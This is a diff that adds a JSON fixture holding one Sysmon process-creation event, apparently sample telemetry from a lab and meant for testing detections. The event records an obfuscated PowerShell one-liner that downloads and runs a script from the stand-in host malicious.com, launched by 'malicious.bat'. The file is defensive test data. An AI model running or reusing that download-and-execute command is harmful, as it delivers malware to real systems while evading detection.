@@ -1,0 +1,23 @@
+[{
+  "TenantId": "54b708be-a187-41a9-bb08-c8f8d95d5e2f",
+  "SourceSystem": "OpsManager",
+  "TimeGenerated": "2025-02-24T14:25:02.2057707Z",
+  "Source": "Microsoft-Windows-Sysmon",
+  "EventLog": "Microsoft-Windows-Sysmon/Operational",
+  "Computer": "dc1-mon",
+  "EventLevel": 4,
+  "EventLevelName": "Information",
+  "ParameterXml": "<Param>-</Param><Param>2025-02-24 14:25:02.199</Param><Param>{3d7a6f6f-813e-67bc-9a01-000000000300}</Param><Param>4832</Param><Param>C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe</Param><Param>10.0.19041.1</Param><Param>Windows PowerShell</Param><Param>Microsoft Windows PowerShell</Param><Param>Microsoft Corporation</Param><Param>PowerShell.EXE</Param><Param>p^o^w^e^r^s^h^e^l^l.exe -c `I`E`X (N`e`w-O`b`j`e%c%t% N%e%t.W%e%b%C%l%i%e%n%t).D`o`w`n`l`o`a`d`S`t`r`i`n`g('http://malicious.com/payload.ps1')</Param><Param>C:\\Windows\\system32\\</Param><Param>CORP\\jdoe</Param><Param>{3d7a6f6f-804b-67bc-e703-000000000000}</Param><Param>0x4a2b1c</Param><Param>1</Param><Param>Medium</Param><Param>MD5=A91FE5363C1D849B0DC887C3F4D3ADC6,SHA256=DE96A6E69944335375DC1AC238336066889D9FDD91319D31588C38F0C4FA4F69,IMPHASH=F7A5F72C3DA8B1234E92AC9EBC3F1B23</Param><Param>{3d7a6f6f-813e-67bc-9a01-000000000200}</Param><Param>3344</Param><Param>C:\\Windows\\System32\\cmd.exe</Param><Param>cmd.exe /c malicious.bat</Param><Param>CORP\\jdoe</Param>",
+  "EventData": "<DataItem Type=\"System.XmlData\" time=\"2025-02-24T14:25:02.205770700Z\" sourceHealthServiceId=\"1f1a93bd-0db8-40a2-87fb-7c7c5393226e\"><EventData xmlns=\"http://schemas.microsoft.com/win/2004/08/events/event\"><Data Name=\"RuleName\">-</Data><Data Name=\"UtcTime\">2025-02-24 14:25:02.199</Data><Data Name=\"ProcessGuid\">{3d7a6f6f-813e-67bc-9a01-000000000300}</Data><Data Name=\"ProcessId\">4832</Data><Data Name=\"Image\">C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe</Data><Data Name=\"FileVersion\">10.0.19041.1</Data><Data Name=\"Description\">Windows PowerShell</Data><Data Name=\"Product\">Microsoft Windows PowerShell</Data><Data Name=\"Company\">Microsoft Corporation</Data><Data Name=\"OriginalFileName\">PowerShell.EXE</Data><Data Name=\"CommandLine\">p^o^w^e^r^s^h^e^l^l.exe -c `I`E`X (N`e`w-O`b`j`e%c%t% N%e%t.W%e%b%C%l%i%e%n%t).D`o`w`n`l`o`a`d`S`t`r`i`n`g('http://malicious.com/payload.ps1')</Data><Data Name=\"CurrentDirectory\">C:\\Windows\\system32\\</Data><Data Name=\"User\">CORP\\jdoe</Data><Data Name=\"LogonGuid\">{3d7a6f6f-804b-67bc-e703-000000000000}</Data><Data Name=\"LogonId\">0x4a2b1c</Data><Data Name=\"TerminalSessionId\">1</Data><Data Name=\"IntegrityLevel\">Medium</Data><Data Name=\"Hashes\">MD5=A91FE5363C1D849B0DC887C3F4D3ADC6,SHA256=DE96A6E69944335375DC1AC238336066889D9FDD91319D31588C38F0C4FA4F69,IMPHASH=F7A5F72C3DA8B1234E92AC9EBC3F1B23</Data><Data Name=\"ParentProcessGuid\">{3d7a6f6f-813e-67bc-9a01-000000000200}</Data><Data Name=\"ParentProcessId\">3344</Data><Data Name=\"ParentImage\">C:\\Windows\\System32\\cmd.exe</Data><Data Name=\"ParentCommandLine\">cmd.exe /c malicious.bat</Data><Data Name=\"ParentUser\">CORP\\jdoe</Data></EventData></DataItem>",
+  "EventID": 1,
+  "RenderedDescription": "Process Create: RuleName: - UtcTime: 2025-02-24 14:25:02.199 ProcessGuid: {3d7a6f6f-813e-67bc-9a01-000000000300} ProcessId: 4832 Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe FileVersion: 10.0.19041.1 Description: Windows PowerShell Product: Microsoft Windows PowerShell Company: Microsoft Corporation OriginalFileName: PowerShell.EXE CommandLine: p^o^w^e^r^s^h^e^l^l.exe -c `I`E`X (N`e`w-O`b`j`e%c%t% N%e%t.W%e%b%C%l%i%e%n%t).D`o`w`n`l`o`a`d`S`t`r`i`n`g('http://malicious.com/payload.ps1') CurrentDirectory: C:\\Windows\\system32\\ User: CORP\\jdoe LogonGuid: {3d7a6f6f-804b-67bc-e703-000000000000} LogonId: 0x4A2B1C TerminalSessionId: 1 IntegrityLevel: Medium Hashes: MD5=A91FE5363C1D849B0DC887C3F4D3ADC6,SHA256=DE96A6E69944335375DC1AC238336066889D9FDD91319D31588C38F0C4FA4F69,IMPHASH=F7A5F72C3DA8B1234E92AC9EBC3F1B23 ParentProcessGuid: {3d7a6f6f-813e-67bc-9a01-000000000200} ParentProcessId: 3344 ParentImage: C:\\Windows\\System32\\cmd.exe ParentCommandLine: cmd.exe /c malicious.bat ParentUser: CORP\\jdoe",
+  "AzureDeploymentID": "",
+  "Role": "",
+  "EventCategory": 1,
+  "UserName": "S-1-5-21-3623811015-3361044348-30300820-1013",
+  "Message": "",
+  "MG": "00000000-0000-0000-0000-000000000001",
+  "ManagementGroupName": "AOI-54b708be-a187-41a9-bb08-c8f8d95d5e2f",
+  "Type": "Event",
+  "_ResourceId": "/subscriptions/562db19c-f304-45df-8cc6-e93f7daed8cb/resourcegroups/purplecloud-00o69/providers/microsoft.compute/virtualmachines/dc1"
+}]
